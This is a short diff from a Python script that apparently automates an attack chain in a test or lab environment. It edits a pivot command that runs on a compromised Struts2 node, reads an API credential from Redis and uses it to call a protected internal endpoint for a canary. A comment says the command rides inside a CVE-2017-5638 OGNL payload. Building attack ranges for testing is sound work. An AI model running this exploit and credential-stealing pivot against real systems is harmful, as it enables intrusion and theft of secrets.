@@ -118,7 +118,7 @@ canary_file = sys.argv[2]
 # The pivot command runs ON the Portal node: it reads the Redis credential and
 # calls the protected Records endpoint. The redis-cli/python3 fallback covers
 # whichever toolset the struts2:2.3.30 image happens to provide.
-pivot = r'''cred=$(redis-cli -h cache -p 6379 GET records:api:credential 2>/dev/null || python3 -c 'import socket; s=socket.create_connection(("cache",6379)); s.sendall(b"GET records:api:credential\r\n"); print(s.recv(1024).decode().splitlines()[-1])'); curl -s -H "Authorization: Bearer $cred" http://records:8084/api/internal/canary'''
+pivot = r'''cred=$(redis-cli -h cache -p 6379 GET records:api:credential 2>/dev/null || python -c 'import socket; s=socket.create_connection(("cache",6379)); s.sendall("GET records:api:credential\r\n"); print(s.recv(1024).splitlines()[-1])'); curl -s -H "Authorization: Bearer $cred" http://records:8084/api/internal/canary'''
 
 # Known S2-045 (CVE-2017-5638) OGNL payload. Only <PIVOT_CMD> is substituted,
 # URL-encoded for placement in the Content-Type header.
